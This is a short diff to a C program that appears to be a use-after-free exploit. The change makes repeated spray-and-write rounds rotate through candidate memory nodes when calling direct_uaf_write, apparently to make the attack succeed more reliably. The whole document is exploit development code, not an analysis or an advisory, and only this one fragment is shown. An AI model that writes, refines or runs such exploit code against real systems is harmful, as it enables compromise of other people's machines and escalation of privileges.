@@ -2729,7 +2729,10 @@ int main(int argc, char **argv) {
                        round + 1, cur_mode, cur_delay, avc_sched_n);
 
             if (cur_mode == 0) {
-                int ci = rep_n - 1;
+                /* Rotate over candidates across rounds: newest first, then
+                 * the next one, so repeated rounds do not retry the same
+                 * node.  ncand == 1 keeps the old behavior. */
+                int ci = rep_n - 1 - (round % rep_n);
 
                 if (direct_uaf_write(rb.cand[ci] + 28, spray_n,
                                      spread_ms) < 0) {
